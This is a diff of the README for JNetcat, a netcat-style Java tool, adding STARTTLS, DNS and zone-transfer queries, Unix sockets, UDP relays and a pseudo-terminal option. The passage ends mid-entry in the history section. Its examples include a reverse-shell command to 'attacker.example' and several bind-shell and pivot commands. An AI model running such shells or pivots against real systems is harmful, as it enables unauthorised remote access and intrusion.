@@ -7,15 +7,17 @@
 
 ```
 jnc [options] [host] [port]      connect as a client (-z: port scan, ranges and lists allowed)
+jnc -U [options] <path>          connect to a Unix domain socket (listen with -lU <path>)
 jnc -l [options] <port>          listen as a server
 jnc --jn-http [options] [port]   serve the current directory over HTTP (static files)
 jnc --jn-nmap [options] <target> nmap-style scan: CIDR/ranges, top ports, service detection, reports
 jnc --jn-ping [options] <target...>      TCP ping benchmark: repeated connect timing, ranking, watchdog
+jnc --jn-dns <type> [name...]            one-shot DNS query: A, AAAA, MX, TXT, NS, PTR, SOA, CNAME, ANY, AXFR
 jnc --jn-hash <algo> [file...]           hash files or stdin (md5, sha1, sha256, sha384, sha512)
 jnc --jn-encode <fmt> [file]             encode base64, base64url or hex (--jn-decode reverses)
 jnc --jn-hexdump [file]                  hexdump a file or stdin (ASCII column left, hex bytes right)
-jnc --jn-forward <local>=<host>:<port>   TCP port forwarding / pivot relay
-jnc --jn-proxy-server [options] <port>   SOCKS5 + HTTP CONNECT proxy server
+jnc --jn-forward <local>=<host>:<port>   TCP port forwarding / pivot relay (-u: UDP relay)
+jnc --jn-proxy-server [options] <port>   SOCKS5 (CONNECT + UDP ASSOCIATE) + HTTP CONNECT proxy server
 ```
 
 ## Download
@@ -108,23 +110,23 @@ host interoperate directly: client/server, `-k`, `--ssl`, `--jn-handler`, `--jn-
 ```
 # Windows listens, Linux connects (echo server)
 jnetcat.exe -l -k --jn-handler echo --jn-bind 0.0.0.0 9000
-./jnetcat-2.3.4-linux-x64 -q 1 192.168.1.20 9000
+./jnetcat-2.4.0-linux-x64 -q 1 192.168.1.20 9000
 
 # Linux listener in the background (systemd, nohup, container): stdin is at EOF at once, and the
 # Ncat default would half-close the client output on the first connection -> use --no-shutdown
-./jnetcat-2.3.4-linux-x64 -l -k --no-shutdown --jn-handler echo 9000
+./jnetcat-2.4.0-linux-x64 -l -k --no-shutdown --jn-handler echo 9000
 
 # Binary-safe file transfer between the two hosts (SHA-256 printed on both sides)
 jnetcat.exe -l --jn-receive report.bin 9001
-./jnetcat-2.3.4-linux-x64 --jn-send report.bin 192.168.1.20 9001
+./jnetcat-2.4.0-linux-x64 --jn-send report.bin 192.168.1.20 9001
 
 # Per-connection command: the command is OS-specific (cmd.exe /c on Windows, sh -c on Unix)
 jnetcat.exe -l -k -c "dir" 9002
-./jnetcat-2.3.4-linux-x64 -l -k -e /bin/sh 9003
+./jnetcat-2.4.0-linux-x64 -l -k -e /bin/sh 9003
 
 # Text sent to a Windows-side program: CRLF with -C; Unix peers expect LF (default)
 jnetcat.exe -l 9004
-./jnetcat-2.3.4-linux-x64 -C 192.168.1.20 9004
+./jnetcat-2.4.0-linux-x64 -C 192.168.1.20 9004
 ```
 
 * `-e`, `-c` and `--jn-handler shell` run commands through `cmd.exe /c` on Windows and `sh -c` on Unix:
@@ -133,7 +135,7 @@ jnetcat.exe -l 9004
   `--jn-receive` for binary files and non-ASCII content.
 * Listeners bind all interfaces by default (`--jn-bind` to restrict) and are subject to the host firewall
   (inbound rule on Windows, `ufw`/`firewalld`/`nftables` on Linux).
-* `-U/--unixsock` is not supported; use TCP between hosts.
+* Unix domain sockets are local to one host (`-U/--unixsock`); TCP is still the way to talk between hosts.
 
 ### Options (netcat / Ncat compatible)
 
@@ -141,6 +143,7 @@ jnetcat.exe -l 9004
 |---|---|
 | `-4`, `--ipv4` / `-6`, `--ipv6` | IPv4 / IPv6 addresses only |
 | `-l`, `--listen` | bind and listen for incoming connections |
+| `-U`, `--unixsock` | use a Unix domain socket: the positional argument is the socket path |
 | `-k`, `--keep-open` | listen mode: accept multiple connections concurrently (alias `--keep`) |
 | `-m`, `--max-conns <n>` | listen mode: maximum simultaneous connections (requires `-k`, default 100, TCP only) |
 | `-u`, `--udp` | use UDP instead of TCP |
@@ -162,6 +165,7 @@ jnetcat.exe -l 9004
 | `-C`, `--crlf` | use CRLF as end-of-line sequence |
 | `-e`, `--exec <command>` | run a program connected to the socket (TCP) |
 | `-c`, `--sh-exec <command>` | run a shell command connected to the socket (TCP) |
+| `--jn-pty` | with `-e`/`-c`: run the command on a pseudo-terminal via the OS `script` utility (Unix only) |
 | `-o`, `--output <file>` | dump session data (sent and received) to a file |
 | `-x`, `--hex-dump <file>` | dump session data (sent and received) as hex to a file |
 | `--append-output` | append to `-o`/`-x` files instead of truncating them |
@@ -194,7 +198,8 @@ Options can be grouped (`-zv`, `-lkv`) and values attached (`-w5`, `-p8080`) or 
 | `--jn-handler <kind>` | listen handler: `basic` (default), `echo`, `quote`, `shell` (`exec` alias), `http` (`web` alias) |
 | `--jn-http` | serve the current directory over HTTP (implies `-l -k --jn-handler http`, default port 8000) |
 | `--jn-root <dir>` | with `--jn-http` / `--jn-handler http`: directory to serve (default: current directory) |
-| `--jn-curl <url>` | one HTTP request (curl-like subset): `--data`/`--data-binary`, `-H`, `-o`, `--include`, `--head`, `-L`, exit code on 4xx/5xx — see [HTTP request](#http-request---jn-curl) |
+| `--jn-curl <url>` | one HTTP request (curl-like subset): `--data`/`--data-binary`, `-H`, `--user`, `--cookie`, `--cookie-jar`, `-F/--form`, `-o`, `--include`, `--head`, `-L`, exit code on 4xx/5xx — see [HTTP request](#http-request---jn-curl) |
+| `--jn-starttls <proto>` | client: negotiate STARTTLS before the TLS handshake (`smtp`, `imap`, `pop3` or `ldap`); the `--ssl-*` options apply, `--ssl` is implied — see [STARTTLS](#starttls---jn-starttls) |
 | `--jn-quotes <file>` | quotes file for the quote server (default `conf/quotes.txt`, UDP only) |
 | `--jn-bind <address>` | address to bind to in listen mode (default: all interfaces) |
 | `-f`, `--jn-profile <file>` | load defaults from a `.properties` profile |
@@ -229,8 +234,10 @@ Options can be grouped (`-zv`, `-lkv`) and values attached (`-w5`, `-p8080`) or 
 | `--jn-encode <fmt>` | encode one file or stdin: `base64`, `base64url` or `hex` to stdout or `-o` |
 | `--jn-decode <fmt>` | decode `base64`, `base64url` or `hex` (white space and hex `:` separators ignored) |
 | `--jn-hexdump [file]` | hexdump one file or stdin: 16 bytes per line, 8-digit offset, ASCII column on the left, hex bytes on the right; stdout or `-o` |
-| `--jn-forward <local>=<host>:<port>` | TCP port relay (repeatable): `[addr:]port=host:port`, multi-client |
-| `--jn-proxy-server <port>` | serve SOCKS5 (CONNECT) and HTTP CONNECT on one port (multi-client, `--ssl` listener) |
+| `--jn-forward <local>=<host>:<port>` | port relay (repeatable): `[addr:]port=host:port`, multi-client; with `-u` the relay is UDP (see [TCP port forwarding](#tcp-port-forwarding---jn-forward)) |
+| `--jn-proxy-server <port>` | serve SOCKS5 (CONNECT and UDP ASSOCIATE) and HTTP CONNECT on one port (multi-client, `--ssl` listener) |
+| `--jn-dns <type>` | one-shot DNS query mode for every positional name (`A`, `AAAA`, `MX`, `TXT`, `NS`, `PTR`, `SOA`, `CNAME`, `ANY`, `AXFR`) — see [DNS queries](#dns-queries---jn-dns) |
+| `--jn-dns-server <host[:port]>` | DNS server for `--jn-dns` (default: the system resolver, port 53) |
 
 ## Output formats (`--jn-format`)
 
@@ -353,10 +360,110 @@ Output and exit codes:
 * Header names are canonicalised (`Content-Type`) and repeated response headers are printed on
   separate lines; HTTP/2 responses have no reason phrase.
 
+Authentication, cookies and forms:
+
+* `--user <user:password>` adds `Authorization: Basic <base64>` to every request (the password may be
+  empty: `--user admin:`; cannot be combined with `-H 'Authorization: …'`). `Authorization` is
+  dropped when a redirect crosses to another origin.
+* `--cookie <name=value[; name=value]>` sends a `Cookie` header; repeatable, and `--cookie @file`
+  loads `name=value` lines from a file (one per line, `#` comments).
+* `--cookie-jar <file>` writes the cookies received in `Set-Cookie` headers as `name=value` lines
+  (a flat jar, no domain/path scoping; `Max-Age=0` or a negative value removes the cookie). Combine
+  `--cookie @jar --cookie-jar jar` for a persistent session across invocations.
+* `-F/--form <name=value>` and `-F/--form name=@file` build a streamed `multipart/form-data` body
+  (repeatable; the boundary and `Content-Type` are generated; a file part carries `filename` and
+  its MIME type). A form body defaults the method to `POST`; `--form` and `--data`/`--data-binary`
+  are mutually exclusive. A missing upload file is a configuration error (exit code 1).
+
 Not supported in this mode: `-4/-6`, `-n`, `-s`/`-p` source binding, `-u`, SOCKS5 proxies, gzip
 decoding, `--ssl` itself (TLS is selected by an `https://` URL), `--ssl-servername`/`--ssl-alpn`/
 `--jn-tls-info`, and the other Ncat options (`-k`, `-m`, `-i`, `-d`, `-x`, `--jn-format`… are
-rejected with a clear message).
+rejected with a clear message). Cookie attributes other than `Max-Age` are not interpreted, and
+`--form` text values are sent verbatim (no `@file`/`<file` value expansion).
+
+## STARTTLS (`--jn-starttls`)
+
+`jnc --jn-starttls <proto> [ssl options] host port` connects in plaintext, negotiates the protocol
+STARTTLS command and then runs the normal TLS handshake on the same socket. Supported protocols:
+`smtp` (reads the 220 greeting, sends `EHLO`, reads the multiline 250 reply, sends `STARTTLS`,
+expects 220), `imap` (`a001 STARTTLS`, expects `a001 OK`, skipping untagged lines), `pop3` (`STLS`,
+expects `+OK`) and `ldap` (StartTLS ExtendedRequest, OID `1.3.6.1.4.1.1466.20037`, expects
+resultCode 0; the diagnostic message is shown on failure). The `--ssl-noverify`, `--ssl-trustfile`,
+`--ssl-servername`, `--ssl-alpn`, `--ssl-ciphers` and `--jn-tls-info` options apply as usual; `--ssl`
+is implied (`--jn-starttls` is client mode, TCP only).
+
+```
+jnc --jn-starttls smtp mail.example.com 587          # SMTP submission, STARTTLS then TLS
+jnc --jn-starttls imap --ssl-noverify lab.local 143  # IMAP STARTTLS, no certificate check
+jnc --jn-starttls pop3 pop.example.com 110
+jnc --jn-starttls ldap --cacert corp.pem dc1.corp 389
+```
+
+Unlike `--ssl` alone, the port speaks the plaintext protocol first (like `openssl s_client
+-starttls`). A refused or unexpected reply fails with the server's answer (`error: STARTTLS smtp
+with host:587 failed (server answered '454 4.7.0 …')`).
+
+## Pseudo-terminal for `-e/-c` (`--jn-pty`)
+
+`--jn-pty` runs the `-e`/`-c` command on a pseudo-terminal by wrapping it in the OS `script`
+utility, so interactive programs see a TTY (shell prompts, line editing, Ctrl+C reaches the
+foreground process). On Linux the wrapper is `script -qec "<command>" /dev/null` (util-linux); on
+macOS/BSD it is `script -q /dev/null /bin/sh -c "<command>"`. The `-e` command line is
+shell-quoted before being passed to the shell.
+
+`--jn-pty` requires `-e` or `-c` and is Unix only: on Windows JNetcat rejects it with an explicit
+error (there is no pty helper in the box). The PTY itself is provided by the OS tool, exactly like
+ICMP echo delegates to the OS `ping` binary; nothing is added to the bundled runtime.
+
+```
+jnc -l -c "/bin/sh -i" --jn-pty 4444             # interactive bind shell (Unix)
+jnc --jn-pty -e /bin/sh attacker.example 4444    # interactive reverse shell client side
+```
+
+## Unix domain sockets (`-U/--unixsock`)
+
+`jnc -U /path/to/socket` connects to a Unix domain socket; `jnc -lU /path/to/socket` listens on one
+(`-k` accepts several clients concurrently, bounded by `-m`). The positional argument is the socket
+path instead of a port. Client and server behave like the TCP ones: stdin lines are sent, received
+bytes go to the output sink (`-o`/`-x`, `--jn-format`), `--jn-send`/`--jn-receive` transfer files,
+`--jn-handler basic|echo|shell` and `-C`/`-d`/`-q`/`-W` work; the server removes the socket file when
+it stops. `-U` is client/listen mode only and rejects `--ssl`, `--proxy`, `-e/-c`, the `http`
+handler, `--allow`/`--deny`, `-s`/`-p`, `-4/-6` and `-i` with explicit messages (Unix sockets have
+no peer addresses or UDP, and idle timeouts are not supported).
+
+```
+jnc -U /var/run/docker.sock                          # talk to a local service
+printf "GET /info HTTP/1.0\r\n\r\n" | jnc -U /tmp/app.sock
+jnc -lU /tmp/jnc.sock --jn-handler echo              # one-shot echo server
+jnc -l -k -U /tmp/jnc.sock --jn-handler shell        # one command per line, keep listening
+```
+
+## DNS queries (`--jn-dns`)
+
+`jnc --jn-dns <type> [name...]` sends one recursive query per name and prints one tab-separated
+line per record (`name ttl class type data`):
+
+```
+jnc --jn-dns A example.com
+jnc --jn-dns MX --jn-dns-server 1.1.1.1 example.com
+jnc --jn-dns TXT --jn-dns-server 10.0.0.2:5353 intranet.local
+jnc --jn-dns PTR 10.0.0.5
+jnc --jn-dns AAAA example.com -o dns.txt
+jnc --jn-dns AXFR --jn-dns-server 10.0.0.2 corp.local
+```
+
+* Types: `A`, `AAAA`, `NS`, `CNAME`, `SOA`, `PTR`, `MX`, `TXT`, `ANY` and `AXFR`. Several names can
+  be given; each is queried in order.
+* Transport: UDP by default; a truncated answer (`TC` bit set) is retried over TCP; `AXFR` always
+  uses TCP and prints every record of the zone transfer until the closing SOA.
+* `--jn-dns-server <host[:port]>` selects the server (default port 53). Without it the system
+  resolver is used: `nameserver` lines of `/etc/resolv.conf` on Unix, the Windows TCP/IP interface
+  `NameServer`/`DhcpNameServer` registry values on Windows (read through `reg.exe`; `-w` bounds the
+  query, default 10s). When several system servers exist they are tried in order.
+* RDATA of the supported types is rendered as text (A/AAAA addresses, MX `preference host`,
+  quoted TXT strings, SOA fields); other types are shown as hex. A non-zero RCODE (`NXDOMAIN`,
+  `SERVFAIL`, …) is an error on stderr and exit code 1; `-o <file>` writes the record lines to a
+  file (`--append-output` appends).
 
 ## Port scanning (nmap-style subset)
 
@@ -613,7 +720,7 @@ head -c 32 payload.bin | jnc --jn-hexdump -o dump.txt # stdin to a dump file
 
 ## Pivoting: port forwarding and proxy
 
-### TCP port forwarding (`--jn-forward`)
+### Port forwarding (`--jn-forward`)
 
 `jnc --jn-forward [addr:]port=host:port` listens locally and relays every client to a fixed target
 (the classic socat/relay pivot). The option is repeatable, multi-client by default, and `=` keeps the
@@ -624,6 +731,7 @@ jnc --jn-forward 127.0.0.1:8080=10.0.0.5:80          local forward on the pivot 
 jnc --jn-forward 8080=localhost:9000                 bind all interfaces, relay to localhost:9000
 jnc --jn-bind 127.0.0.1 --allow 10.8.0.0/24 --jn-forward 8080=10.0.0.5:80 --jn-forward 8443=10.0.0.6:443
 jnc --jn-forward '[::1]:8080=[::1]:80'               IPv6 literals are bracketed
+jnc -u --jn-forward 127.0.0.1:5353=10.0.0.2:53       UDP relay (one upstream socket per client)
 ```
 
 * Each listener has its own target (`host:port`, resolved at startup; unresolved targets fail the
@@ -635,9 +743,14 @@ jnc --jn-forward '[::1]:8080=[::1]:80'               IPv6 literals are bracketed
 * Half-close is propagated (`shutdownOutput` on EOF both ways), so request/response protocols that
   end with EOF work; relay events (`Forward 8080 -> 10.0.0.5:80 from 10.8.0.3`, byte counters) go to
   stderr, stdout stays empty.
-* Forward mode is plain TCP only: `--ssl`, `-e/-c`, `-o/-x`, `-p`, UDP and positional arguments are
-  rejected with explicit errors. TLS still works end-to-end through the tunnel (a browser/tool talking
-  HTTPS to the local port ends up talking to the internal HTTPS service).
+* Forward mode is plain TCP by default: `--ssl`, `-e/-c`, `-o/-x`, `-p` and positional arguments
+  are rejected with explicit errors. TLS still works end-to-end through the tunnel (a browser/tool
+  talking HTTPS to the local port ends up talking to the internal HTTPS service).
+* With `-u` the same `--jn-forward` specs relay **UDP**: datagrams from a client address are sent
+  from one upstream socket (ephemeral port) to the target and replies are sent back to the client;
+  `-m` bounds concurrent client sessions (default 100), `-i` closes an idle session (0 = keep),
+  `--allow/--deny`, `-s` and `-I/-O` apply. `--ssl`, `-e/-c`, `-o/-x` and `-p` are rejected for UDP
+  forward too.
 
 ### Proxy server (`--jn-proxy-server`)
 
@@ -655,9 +768,15 @@ curl -x http://127.0.0.1:1080 https://10.0.0.5/                 # HTTP CONNECT t
 ```
 
 * SOCKS5: RFC 1928 greeting, user/password authentication (RFC 1929) when `--proxy-auth` is set,
-  `CONNECT` with IPv4, domain name (resolved by the proxy, `-n` respected) or IPv6; `BIND` and
-  `UDP ASSOCIATE` are refused with `0x07` (`command not supported`). Replies map connection failures
-  to the standard codes (`0x05` refused, `0x04` host unreachable, `0x06` timeout, ...).
+  `CONNECT` with IPv4, domain name (resolved by the proxy, `-n` respected) or IPv6; `BIND` is
+  refused with `0x07` (`command not supported`). Replies map connection failures to the standard
+  codes (`0x05` refused, `0x04` host unreachable, `0x06` timeout, ...).
+* SOCKS5 `UDP ASSOCIATE` (command `0x03`): the server opens one ephemeral UDP relay port per
+  association and answers with `BND.ADDR:BND.PORT`; datagrams carry the standard header (`RSV`,
+  `FRAG` must be 0, `ATYP`/`DST.ADDR`/`DST.PORT` then payload; IPv4, IPv6 and domain names are
+  accepted, `-n` respected) and replies come back with the source address. Datagrams are only
+  accepted from the control connection's client address (and its requested port when non-zero);
+  the association ends when the TCP control connection closes or the `-i` idle timeout expires.
 * HTTP: only `CONNECT host:port HTTP/1.x` is supported (`200 Connection Established`); other methods
   get `405` with `Allow: CONNECT`. `Proxy-Authorization: Basic` is checked when `--proxy-auth` is set
   (`407` + `Proxy-Authenticate` otherwise); target failures answer `502`, timeouts `504`.
@@ -665,7 +784,8 @@ curl -x http://127.0.0.1:1080 https://10.0.0.5/                 # HTTP CONNECT t
   timeout, `-i` idle timeout, `--allow/--deny`, `-s` source address, `-I/-O` buffers, `--ssl` with
   `--ssl-cert`/`--ssl-key` for a TLS listener. Events are logged on stderr (`Proxy SOCKS5 CONNECT
   ... from ...`, byte counters); stdout stays empty.
-* Only TCP tunnels: no UDP relay, no plain HTTP proxy requests (`GET http://...`).
+* Tunnels are SOCKS5 CONNECT, SOCKS5 UDP ASSOCIATE and HTTP CONNECT; there is no plain HTTP proxy
+  (`GET http://...`) and no `BIND`.
 
 ### Outbound proxy (`--proxy`)
 
@@ -763,11 +883,16 @@ Other accepted fields: `exec`, `shExec`, `quotesFile`, `httpRoot`, `sourceAddres
 `sslCiphers`, `sslServername`, `sslAlpn`, `sendFile`, `receiveFile`, `timestamp`, `sslInfo`, `scanThreads`,
 `receiveLimit`, `nmap`, `service`, `topPorts`, `scanProfile`, `targets`, `targetFile`, `exclude`, `reportFile`,
 `reportFormat`, `reverseDns`, `pingCount`, `pingInterval`, `pingTop`, `pingLoop`, `pingStopOnUp`, `pingFailStop`,
-`pingTemplate`, `pingRange`, `pingIcmp`, `pingIcmpBin`, `hash`, `hashCheck`, `encode`, `decode`, `hexdump`, `forward`, `proxy`, `proxyType`, `proxyAuth`.
+`pingTemplate`, `pingRange`, `pingIcmp`, `pingIcmpBin`, `hash`, `hashCheck`, `encode`, `decode`, `hexdump`, `forward`, `proxy`, `proxyType`, `proxyAuth`,
+`startTls`, `unixSocket`, `pty`, `dns`, `dnsServer`.
 Lists (`ports`, `allow`, `deny`, `sslCiphers`, `sslAlpn`, `targets`, `exclude`, `forward`) are comma separated
 (`ports=80, 8000-8002, ssh`); `ports` accepts service names like `--jn-ports`, `forward` takes
 `--jn-forward` specs (`forward=127.0.0.1:8080=10.0.0.5:80,8443=10.0.0.6:443`, implies `mode=forward` when
-no mode is set), `proxy=host:port`, `proxyType=http|socks5`, `proxyAuth=user:pass`. For ping profiles,
+no mode is set), `proxy=host:port`, `proxyType=http|socks5`, `proxyAuth=user:pass`. `startTls=smtp|imap|pop3|ldap`
+enables STARTTLS on the client connection (implies TLS, like `--jn-starttls`), `unixSocket=true`
+makes the host a Unix socket path (`-U`), `pty=true` turns on `--jn-pty` for `exec`/`shExec`, and
+`dns=A|AAAA|MX|TXT|NS|PTR|SOA|CNAME|ANY|AXFR` selects DNS mode (implied when `mode` is absent) with
+the names from `host` and `targets`, queried against `dnsServer=host[:port]`. For ping profiles,
 `pingTemplate` and `pingRange` must be defined together (same rules as `--jn-ping-template` /
 `--jn-ping-range`; `mode=ping` plus a template needs no `host`); `pingIcmp=true` selects ICMP echo
 (no `ports` key) and `pingIcmpBin` overrides the ping executable. `hash=sha256` (+ optional
@@ -785,6 +910,7 @@ jnc -f conf/options.properties -w 2 127.0.0.1 10081     # CLI overrides the prof
 | Feature | Status |
 |---|---|
 | `-4 -6 -l -k -m -u -p -s -w -i -d -I -O -q -n -C -v -z`, `-e -c`, `-o -x`, `--append-output` | identical semantics |
+| `-U/--unixsock` (client and `-lU` server) | ✅ Unix domain sockets; ⚠️ `--ssl`, `--proxy`, `-e/-c`, `--allow/--deny`, `-s/-p`, `-4/-6`, `-i` and the http handler rejected |
 | stdin connected to the socket by default, shutdown on stdin EOF | identical (Ncat default) |
 | `--no-shutdown`, `--recv-only`, `--send-only` | identical |
 | Listen mode reads stdin and sends its lines to connected clients (all of them with `-k`) | identical; ⚠️ lines read while no client is connected are dropped |
@@ -794,7 +920,7 @@ jnc -f conf/options.properties -w 2 127.0.0.1 10081     # CLI overrides the prof
 | Grouped flags (`-zv`) and attached values (`-w5`) | identical |
 | `-p <port>` together with `-l` | accepted as listen port (GNU/busybox-style convenience) |
 | `-W <bytes>` | ⚠️ TCP client only, counts **bytes** (OpenBSD `-W` counts network packets) |
-| `--jn-send`, `--jn-receive`, `--jn-timestamp`, `--jn-tls-info`, `--jn-scan-threads`, `--jn-http`, `--jn-root`, `--jn-nmap`, `--jn-service`, `--jn-ports`, `--jn-top-ports`, `--jn-scan-profile`, `--jn-target-file`, `--jn-exclude`, `--jn-report`, `--jn-report-format`, `--jn-reverse-dns`, `--jn-ping`, `--jn-ping-count`, `--jn-ping-interval`, `--jn-ping-top`, `--jn-ping-icmp`, `--jn-ping-icmp-bin`, `--jn-ping-template`, `--jn-ping-range`, `--jn-ping-loop`, `--jn-ping-stop-on-up`, `--jn-ping-fail-stop`, `--jn-hash`, `--jn-hash-check`, `--jn-encode`, `--jn-decode`, `--jn-hexdump`, `--jn-forward`, `--jn-proxy-server` | ✅ JNetcat extensions (no Ncat equivalent) |
+| `--jn-send`, `--jn-receive`, `--jn-timestamp`, `--jn-tls-info`, `--jn-scan-threads`, `--jn-http`, `--jn-root`, `--jn-nmap`, `--jn-service`, `--jn-ports`, `--jn-top-ports`, `--jn-scan-profile`, `--jn-target-file`, `--jn-exclude`, `--jn-report`, `--jn-report-format`, `--jn-reverse-dns`, `--jn-ping`, `--jn-ping-count`, `--jn-ping-interval`, `--jn-ping-top`, `--jn-ping-icmp`, `--jn-ping-icmp-bin`, `--jn-ping-template`, `--jn-ping-range`, `--jn-ping-loop`, `--jn-ping-stop-on-up`, `--jn-ping-fail-stop`, `--jn-hash`, `--jn-hash-check`, `--jn-encode`, `--jn-decode`, `--jn-hexdump`, `--jn-forward`, `--jn-proxy-server`, `--jn-starttls`, `--jn-dns`, `--jn-dns-server`, `--jn-pty` | ✅ JNetcat extensions (no Ncat equivalent) |
 | `--proxy <host:port>`, `--proxy-type http\|socks5`, `--proxy-auth <user:pass>` | ✅ HTTP CONNECT and SOCKS5 outbound (client and scan); ⚠️ `--proxy-type socks4` is rejected |
 | `-N` | accepted, no-op (already the default) |
 | `-b` | GNU netcat flag: UDP broadcast (not an Ncat option) |
@@ -804,7 +930,7 @@ jnc -f conf/options.properties -w 2 127.0.0.1 10081     # CLI overrides the prof
 | Exit codes | identical: `0` success, `1` error (network, usage, configuration, scan with no open port) |
 | TLS: `--ssl`, `--ssl-cert/key/trustfile`, `--ssl-verify/--ssl-noverify`, `--ssl-ciphers`, `--ssl-servername` | ✅ JDK TLS 1.2/1.3; ⚠️ `--ssl-ciphers` takes JDK cipher suite names (not OpenSSL syntax), private key must be PKCS#8 PEM, TCP only |
 | `--ssl-alpn` | ✅ JNetcat extension: comma separated ALPN protocols (`h2,http/1.1`) |
-| `-t/--telnet`, `-U/--unixsock`, `--sctp` | ❌ not supported (explicit error message) |
+| `-t/--telnet`, `--sctp` | ❌ not supported (explicit error message) |
 | `-g/-G`, `-M/-T`, `--broker`, `--chat`, `--lua-exec` | ❌ not supported |
 
 ## Recipes
@@ -888,6 +1014,25 @@ curl http://127.0.0.1:8080/               # reaches 10.0.0.5:80 through the pivo
 # Pivot: one SOCKS5 + HTTP CONNECT proxy for every tool (proxychains, curl, browser)
 jnc --jn-proxy-server 1080 --jn-bind 127.0.0.1 --proxy-auth user:pass
 
+# UDP pivot: relay DNS queries through a UDP forward
+jnc -u --jn-forward 127.0.0.1:5353=10.0.0.2:53
+
+# STARTTLS (SMTP/IMAP/POP3/LDAP) then TLS, with the usual TLS options
+jnc --jn-starttls smtp --ssl-noverify lab-mail 587
+
+# DNS lookups: records, zone transfer, custom server
+jnc --jn-dns MX example.com
+jnc --jn-dns TXT --jn-dns-server 10.0.0.2 corp.local
+jnc --jn-dns AXFR --jn-dns-server 10.0.0.2 corp.local
+
+# Unix domain socket client/server
+printf "GET /info HTTP/1.0\r\n\r\n" | jnc -U /tmp/app.sock
+jnc -lU /tmp/jnc.sock --jn-handler echo
+
+# Interactive shell on a pseudo-terminal (Unix; uses the OS script utility)
+jnc -l -c "/bin/sh -i" --jn-pty 4444
+jnc --jn-pty -e /bin/sh attacker.example 4444
+
 # Use a proxy for a client connection or a scan (e.g. your own proxy server)
 jnc --proxy 127.0.0.1:1080 --proxy-type socks5 target 22
 jnc --proxy 127.0.0.1:1080 --proxy-type socks5 --jn-nmap 10.0.0.0/24 --jn-top-ports 50
@@ -961,12 +1106,32 @@ musl libc, no shared library) on Linux (see [BUILD.md](BUILD.md)).
   no SOCKS5 proxy, no `-4/-6/-s/-p` binding; `Host`, `Connection`, `Content-Length`, `Expect`, `Upgrade`
   and `Transfer-Encoding` are managed by the client; redirects are followed manually (`--max-redirs`,
   301/302 POST→GET, 303 →GET, 307/308 keep method and body) and `Authorization` is dropped on a new
-  origin; exit code `1` on a 4xx/5xx final status.
-* Port forwarding (`--jn-forward`): plain TCP only (no TLS on the tunnel legs, no UDP), targets resolved
-  at startup, nothing written to stdout, `-m` limits concurrent clients (default 100).
-* Proxy (`--jn-proxy-server`): TCP CONNECT tunnels only — SOCKS5 `BIND`/`UDP ASSOCIATE` and HTTP proxy
-  requests other than `CONNECT` are refused; no upstream chaining inside the server (`--proxy` is for
-  clients and scans); authentication is SOCKS5 user/password or HTTP Basic, there is no PKI client auth.
+  origin; exit code `1` on a 4xx/5xx final status. `--cookie-jar` is a flat `name=value` file (no
+  domain/path scoping, only `Max-Age` is interpreted); `-F/--form` sends `multipart/form-data`
+  (text fields and `name=@file` uploads, streamed with `Content-Length` when the parts have a known
+  size) and cannot be combined with `--data`/`--data-binary`.
+* Port forwarding (`--jn-forward`): plain TCP or, with `-u`, UDP (one upstream socket per client
+  session, `-i` idle close); no TLS on the tunnel legs, targets resolved at startup, nothing
+  written to stdout, `-m` limits concurrent clients/sessions (default 100).
+* Proxy (`--jn-proxy-server`): TCP CONNECT and SOCKS5 `UDP ASSOCIATE` tunnels (one ephemeral UDP
+  relay port per association, `FRAG` != 0 refused); SOCKS5 `BIND` and plain HTTP proxy requests
+  (`GET http://...`) are refused; no upstream chaining inside the server (`--proxy` is for clients
+  and scans); authentication is SOCKS5 user/password or HTTP Basic, there is no PKI client auth.
+* STARTTLS (`--jn-starttls`): client mode only, TCP only; the plaintext exchange is bounded (lines
+  up to 4 KiB, LDAP messages up to 64 KiB) and uses the socket timeout (`-w`, `0` = none). `--ssl`
+  is implied; server mode does not offer STARTTLS.
+* Unix domain sockets (`-U/--unixsock`): client and listen mode only; no TLS, proxy, `-e/-c`,
+  `--allow/--deny`, `-s/-p`, `-4/-6`, `-i` or `http` handler; `-k`/`-m` concurrency on the server
+  side, `-W`, `-C`, `-d`, `-q`, `--jn-send`/`--jn-receive` and the byte handlers work. The socket
+  file is created by `-lU` (an existing path fails with a clear error) and removed on exit.
+* DNS queries (`--jn-dns`): one query per name, queries sent sequentially to the first server that
+  answers (UDP, TCP retry when truncated; AXFR over TCP until the closing SOA); `-w` bounds every
+  query (default 10s). Without `--jn-dns-server` the system resolver address is read from
+  `/etc/resolv.conf` (Unix) or the Windows TCP/IP registry (Windows, through `reg.exe`); when no
+  server can be determined the run fails with an explicit error asking for `--jn-dns-server`.
+* Pseudo-terminal (`--jn-pty`): Unix only; wraps `-e`/`-c` in the OS `script` utility (util-linux
+  syntax on Linux, BSD syntax on macOS/BSD); Windows rejects the option. A missing `script` binary
+  is reported as a start-command error.
 * Port scan (`-z`, `--jn-nmap`): see "Port scanning (nmap-style subset)". TCP connect only (no SYN scan,
   no OS detection, no NSE), target expansion capped at 65536 addresses, hosts scanned sequentially with
   their ports in parallel, `-z -u` still reports success unless sending failed, service probes are
@@ -1001,13 +1166,15 @@ src/main/java/com/ioleak/jnetcat/
 ├── SelfTest.java         build-time self-test run inside the bundled jlink runtime
 ├── cli/                  CliParser (Ncat options), CliOptions, Help
 ├── config/               RunConfig (immutable, validated), profile loader, enums
-├── core/                 NetworkTool, SocketPump; tcp/, udp/, http/ (static web server, HTTP request
-│                         mode),
+├── core/                 NetworkTool, SocketPump; tcp/, udp/, unix/ (Unix domain sockets), http/
+│                         (static web server, HTTP request mode),
 │                         scan/ (port scan, nmap subset, service probes, report/ writers),
 │                         ping/ (TCP connect benchmark, watchdog, report/ writers),
+│                         dns/ (DNS wire codec, queries, zone transfer, system resolver),
 │                         filter/ (hash, base64/base64url/hex and file hexdump tools),
-│                         forward/ (TCP relay), proxy/ (SOCKS5 + HTTP CONNECT server, outbound
-│                         ProxyConnector), process/ (-e/-c), handler/
+│                         forward/ (TCP and UDP relays), proxy/ (SOCKS5 CONNECT + UDP ASSOCIATE,
+│                         HTTP CONNECT server, outbound ProxyConnector), process/ (-e/-c, PTY
+│                         wrapper), handler/
 ├── format/               OutputSink: raw, hex, silent, file dumps; HexDump; ReportFormat
 └── util/                 DurationParser, PortRanges, PortServices, TargetSpecs, HostPort, ReverseDns,
                           AddressResolver, Io
@@ -1016,6 +1183,26 @@ src/main/dist/            files copied as-is to target/dist (jnc.bat, jnc, conf/
 
 ## History
 
+* `v2.4.0` — pentest toolbox pack, still zero dependency outside `java.base`/`java.net.http`:
+  * STARTTLS (`--jn-starttls smtp|imap|pop3|ldap`): the TCP client negotiates the plaintext upgrade
